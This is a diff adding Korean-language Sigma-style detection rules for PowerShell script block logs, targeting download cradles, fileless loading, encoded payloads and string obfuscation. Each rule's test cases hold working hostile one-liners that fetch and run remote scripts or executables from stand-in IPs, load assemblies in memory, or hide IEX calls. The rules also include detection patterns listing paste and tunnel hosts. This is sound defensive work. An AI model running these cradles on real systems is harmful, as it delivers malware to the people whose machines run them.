@@ -1,0 +1,561 @@
+# PowerShell 스크립트 블록(4104) - 다운로드 크래들과 난독화
+area: windows-powershell
+defaults:
+  logsource: {product: windows, category: ps_script}
+  tags: [attack.execution, attack.t1059.001]
+rules:
+  # ------------------------------------------------------------------ 다운로드 크래들
+  - key: ps-webclient-downloadstring-iex
+    title: PowerShell 이 인터넷에서 받은 스크립트를 바로 실행 (WebClient + IEX)
+    description: WebClient 로 원격 스크립트를 문자열로 받아 Invoke-Expression 으로 즉시 실행하는 행위. 파일을 남기지 않는 악성코드 감염의 대표적인 첫 단계다.
+    level: high
+    tags: [attack.command_and_control, attack.t1105]
+    falsepositives: [일부 설치 스크립트]
+    detection:
+      sel_dl:
+        ScriptBlockText|contains: ['.DownloadString(', 'DownloadStringAsync(']
+      sel_iex:
+        ScriptBlockText|re: '(?i)\biex\b|invoke-expression'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'IEX (New-Object Net.WebClient).DownloadString("http://198.51.100.7/a.ps1")'}}
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$w=New-Object System.Net.WebClient; $s=$w.DownloadString("https://dl.example.com/x"); Invoke-Expression $s'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$wc = New-Object System.Net.WebClient; $wc.DownloadString("https://intranet.example.com/status.txt") | Out-File C:\Reports\status.txt'}}
+
+  - key: ps-webclient-downloadfile-then-run
+    title: PowerShell 로 실행 파일을 임시 폴더에 받아 바로 실행
+    description: WebClient.DownloadFile 로 exe/dll 등을 사용자 임시 폴더나 공용 폴더에 저장한 뒤 곧바로 실행하는 행위. 악성코드 드로퍼의 전형적인 동작이다.
+    level: high
+    tags: [attack.command_and_control, attack.t1105]
+    detection:
+      sel_dl:
+        ScriptBlockText|contains: '.DownloadFile('
+      sel_dir:
+        ScriptBlockText|contains: ['$env:TEMP', '$env:APPDATA', '$env:PUBLIC', '\AppData\', '\Users\Public\', '\ProgramData\', '$env:LOCALAPPDATA']
+      sel_run:
+        ScriptBlockText|contains: ['Start-Process', 'Invoke-Item', 'rundll32', 'regsvr32', '[Diagnostics.Process]::Start', 'saps ']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '(New-Object Net.WebClient).DownloadFile("http://198.51.100.7/u.exe","$env:TEMP\u.exe"); Start-Process "$env:TEMP\u.exe"'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '(New-Object Net.WebClient).DownloadFile("https://files.example.com/report.csv","D:\Reports\report.csv"); Import-Csv D:\Reports\report.csv'}}
+
+  - key: ps-webrequest-pipe-iex
+    title: Invoke-WebRequest/Invoke-RestMethod 결과를 바로 실행
+    description: 웹에서 받은 내용을 파이프로 Invoke-Expression 에 넘겨 바로 실행하는 행위. 검증 없이 원격 코드를 실행하므로 공격자가 즐겨 쓴다.
+    level: high
+    tags: [attack.command_and_control, attack.t1105]
+    falsepositives: [Chocolatey/Scoop 같은 패키지 관리자 설치 명령]
+    detection:
+      sel_pipe:
+        ScriptBlockText|re: '(?i)\b(invoke-webrequest|iwr|invoke-restmethod|irm|curl|wget)\b[^\r\n]{0,400}\|\s*(iex|invoke-expression)\b'
+      sel_wrap:
+        ScriptBlockText|re: '(?i)\b(iex|invoke-expression)\s*[\(\$]\s*\(?\s*(invoke-webrequest|iwr|invoke-restmethod|irm)\b'
+      condition: 1 of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'irm http://198.51.100.7/s | iex'}}
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'iex (iwr -UseBasicParsing https://dl.example.com/p.ps1).Content'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Invoke-RestMethod -Uri https://api.example.com/v1/status | ConvertTo-Json | Out-File status.json'}}
+
+  - key: ps-bitstransfer-from-ip
+    title: BITS 로 IP 주소에서 직접 파일 내려받기
+    description: Start-BitsTransfer 로 도메인 없이 IP 주소에서 파일을 받는 행위. 정상 업데이트는 보통 도메인을 쓰므로 공격 서버에서 악성 파일을 받는 정황일 수 있다.
+    level: medium
+    tags: [attack.command_and_control, attack.t1105, attack.t1197]
+    detection:
+      sel:
+        ScriptBlockText|re: '(?i)start-bitstransfer[^\r\n]*https?://\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}'
+      condition: sel
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Start-BitsTransfer -Source http://203.0.113.50/p.dll -Destination C:\Users\Public\p.dll'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Start-BitsTransfer -Source https://download.example.com/kb500.msu -Destination D:\Patches\'}}
+
+  - key: ps-download-from-paste-or-tunnel
+    title: PowerShell 로 붙여넣기 사이트·임시 터널 주소에서 내려받기
+    description: pastebin, paste.ee, transfer.sh, ngrok 같은 익명 공유·터널 서비스에서 스크립트나 파일을 받는 행위. 공격자가 악성 코드를 숨겨 두는 곳으로 자주 쓰인다.
+    level: high
+    tags: [attack.command_and_control, attack.t1105, attack.t1102]
+    detection:
+      sel_dl:
+        ScriptBlockText|re: '(?i)download(string|file|data)|invoke-webrequest|\biwr\b|invoke-restmethod|\birm\b|start-bitstransfer'
+      sel_site:
+        ScriptBlockText|contains: ['pastebin.com/raw', 'paste.ee/r/', 'hastebin.com/raw', 'transfer.sh/', 'temp.sh/', '.ngrok.io', '.ngrok-free.app', '.trycloudflare.com', 'rentry.co/', 'ghostbin.']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$c=(New-Object Net.WebClient).DownloadString("https://pastebin.com/raw/Ab12Cd34")'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Invoke-WebRequest -Uri https://www.example.com/robots.txt -OutFile robots.txt'}}
+
+  - key: ps-downloaddata-assembly-load
+    title: 인터넷에서 받은 .NET 프로그램을 메모리에서 바로 로드
+    description: DownloadData 로 받은 바이트를 디스크에 쓰지 않고 Reflection.Assembly 로 메모리에 올리는 행위. 백신 검사를 피하는 파일리스 공격 기법이다.
+    level: critical
+    tags: [attack.defense_evasion, attack.t1620, attack.t1105]
+    detection:
+      sel_dl:
+        ScriptBlockText|contains: ['DownloadData(', '.Content', 'ReadAsByteArrayAsync']
+      sel_load:
+        ScriptBlockText|contains: ['Reflection.Assembly]::Load(', 'AppDomain]::CurrentDomain.Load(']
+      sel_net:
+        ScriptBlockText|re: '(?i)https?://'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$b=(New-Object Net.WebClient).DownloadData("http://198.51.100.7/t.bin");[System.Reflection.Assembly]::Load($b).EntryPoint.Invoke($null,$null)'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$b=(New-Object Net.WebClient).DownloadData("https://files.example.com/tool.zip");[IO.File]::WriteAllBytes("D:\tools\tool.zip",$b)'}}
+
+  - key: ps-com-xmlhttp-cradle
+    title: COM 개체(XMLHTTP/WinHttp)로 받은 스크립트를 실행
+    description: Msxml2.XMLHTTP 나 WinHttp.WinHttpRequest 같은 COM 개체로 원격 내용을 받아 바로 실행하는 행위. 흔한 탐지를 피하려는 다운로드 방식이다.
+    level: high
+    tags: [attack.command_and_control, attack.t1105, attack.t1559.001]
+    detection:
+      sel_com:
+        ScriptBlockText|contains: ['Msxml2.XMLHTTP', 'Microsoft.XMLHTTP', 'WinHttp.WinHttpRequest', 'Msxml2.ServerXMLHTTP']
+      sel_body:
+        ScriptBlockText|contains: ['ResponseText', 'ResponseBody']
+      sel_iex:
+        ScriptBlockText|re: '(?i)\biex\b|invoke-expression|scriptblock\]::create'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$h=New-Object -ComObject Msxml2.XMLHTTP;$h.open("GET","http://198.51.100.7/a",$false);$h.send();iex $h.responseText'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$h=New-Object -ComObject WinHttp.WinHttpRequest.5.1;$h.Open("GET","https://intranet.example.com/health",$false);$h.Send();Write-Output $h.Status $h.ResponseText'}}
+
+  - key: ps-hidden-ie-com-cradle
+    title: 숨은 인터넷 익스플로러 개체로 스크립트를 받아 실행
+    description: InternetExplorer.Application COM 개체로 페이지를 몰래 열어 본문 글자를 실행하는 행위. 브라우저 트래픽처럼 보이게 해서 감시를 피하려는 수법이다.
+    level: high
+    tags: [attack.command_and_control, attack.t1105, attack.t1559.001]
+    detection:
+      sel_com:
+        ScriptBlockText|contains: 'InternetExplorer.Application'
+      sel_body:
+        ScriptBlockText|contains: ['.Document.Body', 'innerText', 'InnerHTML']
+      sel_iex:
+        ScriptBlockText|re: '(?i)\biex\b|invoke-expression'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$ie=New-Object -ComObject InternetExplorer.Application;$ie.Visible=$false;$ie.Navigate("http://198.51.100.7/p");sleep 5;iex $ie.Document.Body.innerText'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$ie=New-Object -ComObject InternetExplorer.Application;$ie.Visible=$true;$ie.Navigate("https://intranet.example.com/")'}}
+
+  - key: ps-httpclient-getstring-iex
+    title: HttpClient 로 받은 문자열을 바로 실행
+    description: .NET HttpClient 로 원격 스크립트를 받아 Invoke-Expression 으로 실행하는 행위. WebClient 대신 쓰는 변형 다운로드 크래들이다.
+    level: high
+    tags: [attack.command_and_control, attack.t1105]
+    detection:
+      sel_cli:
+        ScriptBlockText|contains: ['Net.Http.HttpClient', 'HttpClient]::new']
+      sel_get:
+        ScriptBlockText|contains: ['GetStringAsync', 'GetAsync', 'ReadAsStringAsync']
+      sel_iex:
+        ScriptBlockText|re: '(?i)\biex\b|invoke-expression|scriptblock\]::create'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$c=New-Object System.Net.Http.HttpClient;$t=$c.GetStringAsync("http://198.51.100.7/x").Result;iex $t'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$c=New-Object System.Net.Http.HttpClient;$r=$c.GetStringAsync("https://api.example.com/version").Result;$r | ConvertFrom-Json'}}
+
+  - key: ps-dns-txt-payload-exec
+    title: DNS TXT 레코드에 숨긴 명령을 받아 실행
+    description: Resolve-DnsName 으로 TXT 레코드를 조회해 그 내용을 실행하는 행위. 웹 차단을 피하려고 DNS 로 악성 명령을 전달하는 수법이다.
+    level: high
+    tags: [attack.command_and_control, attack.t1071.004]
+    detection:
+      sel_dns:
+        ScriptBlockText|re: '(?i)(resolve-dnsname|nslookup)[^\r\n]*\btxt\b'
+      sel_exec:
+        ScriptBlockText|re: '(?i)\biex\b|invoke-expression|frombase64string|scriptblock\]::create'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$t=(Resolve-DnsName -Name cmd.example.com -Type TXT).Strings -join "";iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($t)))'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Resolve-DnsName -Name example.com -Type TXT | Where-Object { $_.Strings -like "v=spf1*" }'}}
+
+  - key: ps-proxy-aware-download-cradle
+    title: 회사 프록시 인증을 이용한 다운로드 크래들
+    description: 기본 네트워크 자격 증명을 프록시에 넘겨 외부에서 스크립트를 받아 실행하는 행위. 프록시가 있는 회사 환경을 노리는 악성 스크립트의 특징이다.
+    level: high
+    tags: [attack.command_and_control, attack.t1105, attack.t1090]
+    detection:
+      sel_proxy:
+        ScriptBlockText|contains: ['DefaultNetworkCredentials', 'DefaultCredentials']
+      sel_p2:
+        ScriptBlockText|contains: ['.Proxy', 'GetSystemWebProxy']
+      sel_dl:
+        ScriptBlockText|contains: ['DownloadString', 'DownloadData']
+      sel_iex:
+        ScriptBlockText|re: '(?i)\biex\b|invoke-expression|assembly\]::load'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$w=New-Object Net.WebClient;$w.Proxy=[Net.WebRequest]::GetSystemWebProxy();$w.Proxy.Credentials=[Net.CredentialCache]::DefaultNetworkCredentials;IEX $w.DownloadString("http://198.51.100.7/s")'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$w=New-Object Net.WebClient;$w.Proxy.Credentials=[Net.CredentialCache]::DefaultNetworkCredentials;$w.DownloadString("https://intranet.example.com/motd.txt")'}}
+
+  - key: ps-downloadstring-raw-ip
+    title: IP 주소에서 직접 스크립트 문자열 내려받기
+    description: 도메인 없이 IP 주소의 HTTP 서버에서 DownloadString 으로 내용을 받는 행위. 공격자가 임시로 띄운 서버에서 다음 단계 코드를 받는 정황일 수 있다.
+    level: medium
+    tags: [attack.command_and_control, attack.t1105]
+    detection:
+      sel:
+        ScriptBlockText|re: '(?i)download(string|data|file)\w*\(\s*[''"]https?://\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}'
+      filter_private:
+        ScriptBlockText|re: '(?i)https?://(10\.|192\.168\.|127\.)'
+      condition: sel and not filter_private
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$x=(New-Object Net.WebClient).DownloadString("http://203.0.113.9:8080/stage2")'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$x=(New-Object Net.WebClient).DownloadString("http://192.168.0.10/config.txt")'}}
+
+  - key: ps-scriptblock-create-from-web
+    title: 웹에서 받은 내용으로 스크립트 블록을 만들어 실행
+    description: '[ScriptBlock]::Create 로 원격에서 받은 문자열을 코드로 바꿔 실행하는 행위. IEX 감시를 피하려는 변형 실행 방법이다.'
+    level: high
+    tags: [attack.command_and_control, attack.t1105]
+    detection:
+      sel_sb:
+        ScriptBlockText|contains: 'ScriptBlock]::Create('
+      sel_dl:
+        ScriptBlockText|re: '(?i)downloadstring|invoke-webrequest|\biwr\b|invoke-restmethod|\birm\b|getstringasync'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '& ([ScriptBlock]::Create((iwr http://198.51.100.7/a -UseBasicParsing).Content))'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$sb=[ScriptBlock]::Create("Get-Service -Name $svc"); Invoke-Command -ComputerName srv01 -ScriptBlock $sb'}}
+
+  - key: ps-download-exe-outfile-start
+    title: Invoke-WebRequest 로 실행 파일을 받아 곧바로 실행
+    description: Invoke-WebRequest -OutFile 로 실행 파일을 사용자 폴더에 저장한 뒤 바로 실행하는 행위. 악성 파일 설치 단계에서 흔히 보인다.
+    level: medium
+    tags: [attack.command_and_control, attack.t1105]
+    falsepositives: [사용자 폴더에 설치하는 일부 업데이트 스크립트]
+    detection:
+      sel_dl:
+        ScriptBlockText|re: '(?i)(invoke-webrequest|\biwr\b|\bcurl\b|\bwget\b)[^\r\n]*-outfile\s+[^\r\n]*\.(exe|dll|scr|com|hta|msi)\b'
+      sel_dir:
+        ScriptBlockText|contains: ['$env:TEMP', '$env:APPDATA', '$env:PUBLIC', '\AppData\', '\Users\Public\', '$env:LOCALAPPDATA']
+      sel_run:
+        ScriptBlockText|contains: ['Start-Process', 'Invoke-Item', 'rundll32', 'regsvr32', 'msiexec', 'saps ']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'iwr http://198.51.100.7/a.exe -OutFile $env:APPDATA\svc.exe; Start-Process $env:APPDATA\svc.exe'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Invoke-WebRequest https://download.example.com/agent.msi -OutFile D:\Installers\agent.msi'}}
+
+  # ------------------------------------------------------------------ 인코딩·압축 페이로드
+  - key: ps-frombase64-decode-iex
+    title: Base64 로 숨긴 스크립트를 풀어서 실행
+    description: FromBase64String 으로 문자열을 풀고 그 결과를 Invoke-Expression 으로 실행하는 행위. 악성 명령을 읽기 어렵게 숨기는 흔한 방법이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1027, attack.t1140]
+    detection:
+      sel_b64:
+        ScriptBlockText|contains: 'FromBase64String'
+      sel_str:
+        ScriptBlockText|contains: ['GetString(', 'ToString(']
+      sel_iex:
+        ScriptBlockText|re: '(?i)\biex\b|invoke-expression|scriptblock\]::create'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'iex ([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String("SQBFAFgA")))'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$cfg=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($env:APP_CONFIG)); $cfg | ConvertFrom-Json'}}
+
+  - key: ps-deflate-base64-script
+    title: Deflate 로 압축하고 Base64 로 감싼 스크립트 실행
+    description: Base64 문자열을 풀고 Deflate 압축을 해제해 나온 스크립트를 실행하는 행위. 악성 스크립트를 두 번 감싸서 숨기는 기법이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1027, attack.t1140]
+    detection:
+      sel_c:
+        ScriptBlockText|contains: 'Compression.DeflateStream'
+      sel_b64:
+        ScriptBlockText|contains: 'FromBase64String'
+      sel_exec:
+        ScriptBlockText|re: '(?i)\biex\b|invoke-expression|scriptblock\]::create|readtoend\(\)\s*\|\s*&'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'IEX (New-Object IO.StreamReader(New-Object IO.Compression.DeflateStream([IO.MemoryStream][Convert]::FromBase64String("7b0HY"),[IO.Compression.CompressionMode]::Decompress))).ReadToEnd()'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$ds=New-Object IO.Compression.DeflateStream($out,[IO.Compression.CompressionMode]::Compress); $in.CopyTo($ds); $ds.Close()'}}
+
+  - key: ps-gzip-base64-script
+    title: GZip 으로 압축하고 Base64 로 감싼 스크립트 실행
+    description: Base64 를 풀고 GZip 압축을 해제한 내용을 바로 실행하는 행위. 공격 도구가 만든 로더 스크립트에서 자주 보인다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1027, attack.t1140]
+    detection:
+      sel_c:
+        ScriptBlockText|contains: 'Compression.GZipStream'
+      sel_b64:
+        ScriptBlockText|contains: 'FromBase64String'
+      sel_exec:
+        ScriptBlockText|re: '(?i)\biex\b|invoke-expression|scriptblock\]::create'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$s=New-Object IO.MemoryStream(,[Convert]::FromBase64String("H4sIAAAA"));iex (New-Object IO.StreamReader(New-Object IO.Compression.GZipStream($s,[IO.Compression.CompressionMode]::Decompress))).ReadToEnd()'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$gz=New-Object IO.Compression.GZipStream($fs,[IO.Compression.CompressionMode]::Compress); $src.CopyTo($gz); $gz.Dispose()'}}
+
+  - key: ps-xor-decode-execute
+    title: XOR 로 숨긴 데이터를 풀어서 실행
+    description: Base64 로 받은 데이터를 -bxor 로 한 바이트씩 풀어서 실행하거나 메모리에 올리는 행위. 백신 시그니처를 피하는 간단한 암호화 기법이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1027, attack.t1140]
+    detection:
+      sel_xor:
+        ScriptBlockText|contains: '-bxor'
+      sel_b64:
+        ScriptBlockText|contains: 'FromBase64String'
+      sel_exec:
+        ScriptBlockText|re: '(?i)\biex\b|invoke-expression|assembly\]::load|scriptblock\]::create|virtualalloc'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$b=[Convert]::FromBase64String($d);for($i=0;$i -lt $b.Length;$i++){$b[$i]=$b[$i] -bxor 0x35};[Reflection.Assembly]::Load($b)'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$crc=0; foreach($x in [Convert]::FromBase64String($sig)){ $crc = $crc -bxor $x }; Write-Output $crc'}}
+
+  - key: ps-securestring-payload-exec
+    title: SecureString 으로 암호화한 스크립트를 풀어서 실행
+    description: ConvertTo-SecureString 의 키 암호화를 악용해 숨긴 코드를 평문으로 바꾼 뒤 실행하는 행위. 정상 용도는 비밀번호 저장이지 코드 실행이 아니다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1027]
+    detection:
+      sel_ss:
+        ScriptBlockText|contains: 'ConvertTo-SecureString'
+      sel_key:
+        ScriptBlockText|re: '(?i)-key\s'
+      sel_plain:
+        ScriptBlockText|contains: ['PtrToStringAuto', 'PtrToStringBSTR', 'PtrToStringUni', 'GetNetworkCredential().Password']
+      sel_iex:
+        ScriptBlockText|re: '(?i)\biex\b|invoke-expression|scriptblock\]::create'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$s=ConvertTo-SecureString $blob -Key (1..16);$p=[Runtime.InteropServices.Marshal]::PtrToStringAuto([Runtime.InteropServices.Marshal]::SecureStringToBSTR($s));iex $p'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$pw=Get-Content C:\Secure\svc.txt | ConvertTo-SecureString -Key $key; $cred=New-Object PSCredential("svc_backup",$pw)'}}
+
+  - key: ps-scriptblock-create-base64
+    title: Base64 를 풀어 스크립트 블록으로 만들어 실행
+    description: Base64 로 숨긴 코드를 [ScriptBlock]::Create 로 변환해 실행하는 행위. IEX 탐지를 피하려는 변형이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1027, attack.t1140]
+    detection:
+      sel:
+        ScriptBlockText|contains|all: ['ScriptBlock]::Create(', 'FromBase64String']
+      condition: sel
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '.([ScriptBlock]::Create([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($p))))'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$sb=[ScriptBlock]::Create($template -f $name); & $sb'}}
+
+  - key: ps-registry-stored-payload-exec
+    title: 레지스트리에 숨겨 둔 코드를 읽어 실행
+    description: 레지스트리 값에 저장해 둔 Base64 코드를 꺼내 실행하는 행위. 파일 없이 재부팅 후에도 살아남는 악성코드(파일리스 지속성)가 쓰는 방식이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1027.011, attack.t1112]
+    detection:
+      sel_reg:
+        ScriptBlockText|re: '(?i)(get-itemproperty|get-itempropertyvalue|\bgp\b|\.getvalue\()[^\r\n]*(hkcu|hklm|hkey_)'
+      sel_b64:
+        ScriptBlockText|contains: ['FromBase64String', 'Compression.']
+      sel_iex:
+        ScriptBlockText|re: '(?i)\biex\b|invoke-expression|scriptblock\]::create|assembly\]::load'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$v=(Get-ItemProperty HKCU:\Software\Classes\AppX0001).Data; iex ([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String($v)))'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$v=(Get-ItemProperty HKLM:\Software\Vendor\Agent).Version; if($v -lt "5.0"){ Write-Warning "update needed" }'}}
+
+  - key: ps-env-variable-payload-exec
+    title: 환경 변수에 숨긴 코드를 꺼내 실행
+    description: 환경 변수에 저장된 문자열을 바로 Invoke-Expression 으로 실행하는 행위. 명령줄에 악성 코드가 드러나지 않게 하는 우회 기법이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1027]
+    detection:
+      sel:
+        ScriptBlockText|re: '(?i)(\biex\b|invoke-expression)\s*\(?\s*(\$env:|\[environment\]::getenvironmentvariable|\(get-item\s+env:|\(gci\s+env:)'
+      condition: sel
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'iex $env:QzR7'}}
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Invoke-Expression ([Environment]::GetEnvironmentVariable("x9","User"))'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$p = $env:ProgramFiles; Join-Path $p "Vendor\agent.exe"'}}
+
+  # ------------------------------------------------------------------ 문자열 난독화
+  - key: ps-char-cast-concatenation
+    title: '[char] 숫자 변환을 길게 이어 붙인 난독화'
+    description: 글자를 [char]73+[char]69 처럼 숫자로 하나씩 만들어 이어 붙이는 행위. 명령어를 읽을 수 없게 숨기는 전형적인 난독화다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1027]
+    detection:
+      sel:
+        ScriptBlockText|re: '(?i)(\[char\]\s*\(?\s*(0x)?[0-9a-f]{1,3}\s*\)?\s*[+,]\s*){8,}'
+      condition: sel
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$c=[char]73+[char]69+[char]88+[char]32+[char]40+[char]78+[char]101+[char]119+[char]45; & $c'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$sep=[char]9; $line = $name + [char]44 + $value; Write-Output $line'}}
+
+  - key: ps-char-array-join-exec
+    title: 숫자 배열을 글자로 바꿔 합친 뒤 실행
+    description: '[char[]] 로 긴 숫자 배열을 글자로 바꾸고 -join 으로 합쳐 실행하는 행위. 악성 명령을 숫자 목록으로 숨기는 난독화다.'
+    level: high
+    tags: [attack.defense_evasion, attack.t1027]
+    detection:
+      sel_arr:
+        ScriptBlockText|re: '(?i)\[char\[\]\]\s*\(?\s*@?\(?\s*\d{2,3}(\s*,\s*\d{2,3}){10,}'
+      sel_join:
+        ScriptBlockText|contains: '-join'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '&([scriptblock]::Create(([char[]](73,69,88,32,40,78,101,119,45,79,98,106) -join "")))'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$letters = [char[]]"server01" -join ","; Write-Host $letters'}}
+
+  - key: ps-format-operator-reorder
+    title: 포맷 연산자로 조각난 명령어를 재조립하는 난독화
+    description: '"{2}{0}{3}{1}" -f 처럼 문자열 조각 순서를 섞었다가 -f 연산자로 다시 맞추는 행위. 명령어 이름을 숨기는 대표적인 난독화 방식이다.'
+    level: high
+    tags: [attack.defense_evasion, attack.t1027]
+    detection:
+      sel:
+        ScriptBlockText|re: '["''](\{\d{1,2}\}){4,}["'']\s*-f\s'
+      condition: sel
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '& ("{2}{0}{3}{1}" -f ''ke-Exp'',''ion'',''Invo'',''ress'') $c'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '"{0} - {1} ({2})" -f $server, $status, $time | Out-File log.txt'}}
+
+  - key: ps-reverse-string-exec
+    title: 거꾸로 뒤집은 문자열을 되돌려 실행
+    description: 명령어를 뒤집어 적어 두었다가 실행할 때 다시 뒤집어 실행하는 행위. 탐지 키워드를 피하려는 난독화 기법이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1027]
+    detection:
+      sel_rev:
+        ScriptBlockText|re: '(?i)\[array\]::reverse|\[-1\s*\.\.\s*-|\[\s*\$\w+\.length\s*\.\.\s*0\s*\]'
+      sel_join:
+        ScriptBlockText|contains: '-join'
+      sel_iex:
+        ScriptBlockText|re: '(?i)\biex\b|invoke-expression|scriptblock\]::create'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$r=")''a/7.001.15.891//:ptth''(gnirtSdaolnwoD.)tneilCbeW.teN tcejbO-weN(";iex ($r[-1..-($r.Length)] -join "")'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$lines=Get-Content app.log; [array]::Reverse($lines); $lines -join "`n" | Set-Content app_rev.log'}}
+
+  - key: ps-backtick-obfuscation
+    title: 명령어 중간에 백틱(`)을 끼워 넣은 난독화
+    description: In`Vo`Ke-Ex`Pres`Sion 처럼 명령어 글자 사이에 백틱을 넣어 키워드 탐지를 피하는 행위. 정상 스크립트는 이런 식으로 쓰지 않는다.
+    level: medium
+    tags: [attack.defense_evasion, attack.t1027]
+    detection:
+      sel:
+        ScriptBlockText|re: '(?i)\b[a-z]*(`[c-dg-mo-qswxyz][a-z\-]*){3,}'
+      condition: sel
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'In`Vo`Ke-Ex`Pres`Sion $payload'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Write-Host "Done`r`n`tAll tasks finished`r`n"; Get-Service `
+            -Name W32Time'}}
+
+  - key: ps-iex-built-from-env-chars
+    title: 환경 변수 글자를 뽑아 IEX 명령을 만드는 난독화
